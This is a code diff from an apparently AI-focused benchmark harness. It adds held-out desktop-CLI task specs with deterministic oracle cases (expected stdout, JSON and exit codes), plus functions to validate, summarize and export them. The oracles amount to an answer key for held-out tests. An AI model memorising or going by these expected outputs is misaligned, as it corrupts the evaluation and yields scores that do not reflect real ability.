+    ),
+    _spec(
+        "desk_10_clipboard_menu_sanitize", "menu-file-selection", "desktop_cli_simulation", "omarchy_port_pattern",
+        "Filter blank and control-character-only entries from clipboard history lines without executing entry contents.",
+        ["no_shell_injection", "no_eval_untrusted", "preserve_input_files"], "utf8_exact",
+        [{"case_id": "strip_blank", "files": {"fixtures/clip.txt": "alpha\n\n   \nbeta\n"}, "argv": ["fixtures/clip.txt"], "expected_exit_code": 0, "expected_stdout": "alpha\nbeta\n", "expected_state_delta": [], "forbidden_patterns": ["eval "]}],
+        ["process_io_exact", "safety_checks_passed", "all_cases_observed"],
+    ),
+    _spec(
+        "desk_11_battery_notify_threshold", "desktop-notification-session", "desktop_cli_simulation", "omarchy_port_pattern",
+        "Read battery percentage and charging status; emit low-battery warning exactly once when discharging at <=15%.",
+        ["idempotent_lockfile", "no_eval_untrusted", "scoped_state_file"], "json_value",
+        [{"case_id": "warn_once", "files": {"state/battery.json": "{\"percent\":12,\"charging\":false}"}, "argv": ["15"], "expected_exit_code": 0, "expected_json": {"warn": True, "percent": 12}, "expected_state_delta": ["state/notified.lock"], "forbidden_patterns": ["eval "]}],
+        ["process_io_exact", "filesystem_final_exact", "safety_checks_passed", "all_cases_observed"],
+    ),
+    _spec(
+        "desk_12_bluetooth_restart_guard", "desktop-device-controls", "desktop_cli_simulation", "omarchy_port_pattern",
+        "Refuse bluetooth restart when active-transfer flag exists unless --force is explicitly passed.",
+        ["guard_active_transfer", "no_eval_untrusted", "no_unscoped_kill"], "json_value",
+        [{"case_id": "blocked_without_force", "files": {"state/active_transfer.flag": "1"}, "argv": [], "expected_exit_code": 1, "expected_json": {"restarted": False, "reason": "active_transfer"}, "expected_state_delta": [], "forbidden_patterns": ["eval "]}],
+        ["process_io_exact", "mock_command_effects_exact", "safety_checks_passed", "all_cases_observed"],
+    ),
+)
+
+
+def validate_task_specs(specs: Any = None, *, min_held_out: int = 40) -> list[dict[str, Any]]:
+    """Validate stratified task specs with deterministic oracles and safety checks."""
+    items = list(STRATIFIED_TASK_SPECS if specs is None else specs)
+    if not items:
+        raise StudyError("task spec list must be non-empty")
+    seen_ids: set[str] = set()
+    held_out_count = 0
+    for index, spec in enumerate(items):
+        label = f"task_specs[{index}]"
+        if not isinstance(spec, dict):
+            raise StudyError(f"{label} must be an object")
+        _keys(
+            spec,
+            {
+                "task_id", "family_id", "split", "stratum", "source_origin",
+                "prompt", "safety_checks", "oracle", "criteria", "timeout_seconds",
+            },
+            label,
+        )
+        task_id = spec["task_id"]
+        if not isinstance(task_id, str) or not ID_RE.fullmatch(task_id):
+            raise StudyError(f"{label}.task_id is malformed")
+        if task_id in seen_ids:
+            raise StudyError(f"duplicate task_id {task_id!r}")
+        seen_ids.add(task_id)
+        if not isinstance(spec["family_id"], str) or not ID_RE.fullmatch(spec["family_id"]):
+            raise StudyError(f"{label}.family_id is malformed")
+        if spec["split"] not in TASK_SPEC_SPLITS:
+            raise StudyError(f"{label}.split {spec['split']!r} is unsupported")
+        if spec["split"] == "held_out":
+            held_out_count += 1
+        if spec["stratum"] not in TASK_SPEC_STRATA:
+            raise StudyError(f"{label}.stratum {spec['stratum']!r} is unsupported")
+        if spec["source_origin"] not in TASK_SPEC_ORIGINS:
+            raise StudyError(f"{label}.source_origin {spec['source_origin']!r} is unsupported")
+        if not isinstance(spec["prompt"], str) or not spec["prompt"].strip():
+            raise StudyError(f"{label}.prompt must be non-empty text")
+        safety = spec["safety_checks"]
+        if not isinstance(safety, list) or not safety or not all(isinstance(s, str) and s.strip() for s in safety):
+            raise StudyError(f"{label}.safety_checks must be a non-empty list of strings")
+        timeout = spec["timeout_seconds"]
+        if type(timeout) not in (int, float) or timeout <= 0:
+            raise StudyError(f"{label}.timeout_seconds must be a positive number")
+        criteria = spec["criteria"]
+        if not isinstance(criteria, list) or not criteria or len(set(criteria)) != len(criteria):
+            raise StudyError(f"{label}.criteria must be a non-empty unique list")
+        if not all(isinstance(c, str) and c in TASK_SPEC_CRITERIA for c in criteria):
+            raise StudyError(f"{label}.criteria contains unsupported criterion ID")
+        if "all_cases_observed" not in criteria or "safety_checks_passed" not in criteria:
+            raise StudyError(f"{label}.criteria must include all_cases_observed and safety_checks_passed")
+        oracle = spec["oracle"]
+        if not isinstance(oracle, dict) or oracle.get("kind") not in TASK_SPEC_ORACLE_KINDS:
+            raise StudyError(f"{label}.oracle.kind is unsupported")
+        cases = oracle.get("cases")
+        if not isinstance(cases, list) or not cases:
+            raise StudyError(f"{label}.oracle.cases must be a non-empty list")
+        seen_cases: set[str] = set()
+        for c_idx, case in enumerate(cases):
+            c_label = f"{label}.oracle.cases[{c_idx}]"
+            if not isinstance(case, dict):
+                raise StudyError(f"{c_label} must be an object")
+            case_id = case.get("case_id")
+            if not isinstance(case_id, str) or not ID_RE.fullmatch(case_id) or case_id in seen_cases:
+                raise StudyError(f"{c_label}.case_id is malformed or duplicate")
+            seen_cases.add(case_id)
+            if type(case.get("expected_exit_code")) is not int or case["expected_exit_code"] < 0:
+                raise StudyError(f"{c_label}.expected_exit_code must be a non-negative integer")
+            if oracle["kind"] == "utf8_exact" and not isinstance(case.get("expected_stdout"), str):
+                raise StudyError(f"{c_label}.expected_stdout must be a string for utf8_exact")
+            if oracle["kind"] in {"json_value", "json_lines"} and "expected_json" not in case:
+                raise StudyError(f"{c_label}.expected_json is required for {oracle['kind']}")
+            if not isinstance(case.get("files"), dict):
+                raise StudyError(f"{c_label}.files must be an object")
+            if not isinstance(case.get("argv"), list) or not all(isinstance(a, str) for a in case["argv"]):
+                raise StudyError(f"{c_label}.argv must be a list of strings")
+            if not isinstance(case.get("expected_state_delta"), list):
+                raise StudyError(f"{c_label}.expected_state_delta must be a list")
+            if not isinstance(case.get("forbidden_patterns"), list):
+                raise StudyError(f"{c_label}.forbidden_patterns must be a list")
+    if held_out_count < min_held_out:
+        raise StudyError(f"expected at least {min_held_out} held_out task specs, found {held_out_count}")
+    return items
+
+
+def summarize_task_specs(specs: Any = None) -> dict[str, Any]:
+    """Validate and return a structured summary of stratified task specs."""
+    validated = validate_task_specs(specs)
+    return {
+        "schema": "execute.ai-productivity.task-specs-summary/1",
+        "status": "validated_pending_external_live_llm_runs",
+        "total_tasks": len(validated),
+        "held_out_tasks": sum(s["split"] == "held_out" for s in validated),
+        "by_stratum": dict(sorted(Counter(s["stratum"] for s in validated).items())),
+        "by_origin": dict(sorted(Counter(s["source_origin"] for s in validated).items())),
+        "unique_families": len({s["family_id"] for s in validated}),
+        "total_oracle_cases": sum(len(s["oracle"]["cases"]) for s in validated),
+        "specs_sha256": digest_bytes(canonical_json_bytes(validated)),
+        "claim": "none",
+    }
+
+
+def export_task_specs(out_path: Path, *, include_oracles: bool = False, specs: Any = None) -> dict[str, Any]:
+    """Export validated task specs as prompt-only (oracle-hashed) or full oracle bundle."""
+    validated = validate_task_specs(specs)
+    exported_tasks = []
+    for spec in validated:
+        if include_oracles:
+            exported_tasks.append(spec)
+        else:
+            exported_tasks.append({
+                "task_id": spec["task_id"],
+                "family_id": spec["family_id"],
+                "split": spec["split"],
+                "stratum": spec["stratum"],
+                "source_origin": spec["source_origin"],
+                "prompt": spec["prompt"],
+                "safety_checks": spec["safety_checks"],
+                "criteria": spec["criteria"],
+                "timeout_seconds": spec["timeout_seconds"],
+                "oracle_sha256": digest_bytes(canonical_json_bytes(spec["oracle"])),
+            })
+    bundle = {
+        "schema": "execute.ai-productivity.task-specs-bundle/1",
+        "includes_oracles": include_oracles,
+        "status": "pending_external_live_llm_runs",
+        "task_count": len(exported_tasks),
+        "specs_sha256": digest_bytes(canonical_json_bytes(validated)),
+        "tasks": exported_tasks,
+        "claim": "none",
+    }
+    if out_path.exists() or out_path.is_symlink():
+        raise StudyError(f"refusing to overwrite task specs bundle: {out_path}")
+    out_path.parent.mkdir(parents=True, exist_ok=True)
+    out_path.write_text(json.dumps(bundle, sort_keys=True, indent=2) + "\n", encoding="utf-8")
+    return bundle
+
+
 def main() -> int:
     parser = argparse.ArgumentParser(description=__doc__)
     commands = parser.add_subparsers(dest="command", required=True)
+    commands.add_parser("validate-specs", help="validate the 48 stratified held-out task specs and deterministic oracles")
+    export_specs_parser = commands.add_parser("export-specs", help="export prompt-only (oracle-hashed) or full oracle task specs bundle")
+    export_specs_parser.add_argument("--out", required=True, type=Path)
+    export_specs_parser.add_argument("--include-oracles", action="store_true")
     candidate_parser = commands.add_parser("verify-candidate")
     candidate_parser.add_argument("--corpus-dir", required=True, type=Path)
     plan_parser = commands.add_parser("make-plan")
@@ -2899,7 +3424,19 @@ def main() -> int:
             command.add_argument("--out", type=Path)
     args = parser.parse_args()
     try:
-        if args.command == "verify-candidate":
+        if args.command == "validate-specs":
+            result = summarize_task_specs()
+        elif args.command == "export-specs":
+            bundle = export_task_specs(args.out, include_oracles=args.include_oracles)
+            result = {
+                "status": "specs_exported",
+                "out": str(args.out),
+                "task_count": bundle["task_count"],
+                "includes_oracles": bundle["includes_oracles"],
+                "specs_sha256": bundle["specs_sha256"],
+                "claim": "none",
+            }
+        elif args.command == "verify-candidate":
             result = verify_corpus_candidate(args.corpus_dir)
         elif args.command == "make-plan":
             result = _make_plan_command(args)
